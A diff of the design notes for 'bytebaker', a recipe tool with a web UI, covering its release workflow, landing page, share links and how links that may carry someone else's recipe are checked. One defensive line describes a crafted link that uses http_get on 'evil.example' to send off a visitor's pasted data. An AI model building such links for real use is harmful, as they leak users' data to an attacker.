@@ -49,9 +49,12 @@ The three published crates (package names above; library names stay `bb_core`,
 `bb_cli`, `bb_macros`) are released together at one version and pin each
 other with `=version`. A tag push runs `.github/workflows/release.yml`, which
 publishes them in dependency order using crates.io Trusted Publishing, then
-attaches a Linux binary to a GitHub release and deploys GitHub Pages
-(`pages.yml`: the web UI at `/`, the book at `/book/`, built by `mise run
-site`). Pages deploys only from release tags (or by hand, defaulting to the
+creates a GitHub release with binaries for Linux (static musl), macOS and
+Windows (`binaries.yml`), and deploys GitHub Pages (`pages.yml`: the landing
+page from `landing/` at `/`, the web UI at `/app/`, the book at `/book/`,
+built by `mise run site`). The landing page is hand-written HTML with real
+text for search engines; its examples' "Open in the app" links are share
+links built in the browser with `CompressionStream("deflate-raw")`. Pages deploys only from release tags (or by hand, defaulting to the
 latest tag). That way the web UI never offers operations the crates.io `bytebaker`
 lacks, and exported recipes always run. CI (`ci.yml`) only builds the site.
 Actions are pinned to commit SHAs (Dependabot updates them), and release/Pages
@@ -231,6 +234,11 @@ might carry someone else's recipe, so:
 Otherwise a crafted link with `http_get("https://evil.example/{}")` and
 auto-run (on by default) would send off whatever the visitor last pasted:
 CORS stops a page reading the response, not the request going out.
+
+A `hashchange` event (a link pasted into the address bar of an open app,
+or followed from within it) reloads the page, so it goes through the same
+check; the app's own address-bar updates use `history.replaceState`, which
+fires none.
 
 **Share links.** The Share button builds `#z=<data>`: JSON with the recipe,
 per-line flag, variables and (if "include input" is ticked, up to 1 MiB) the
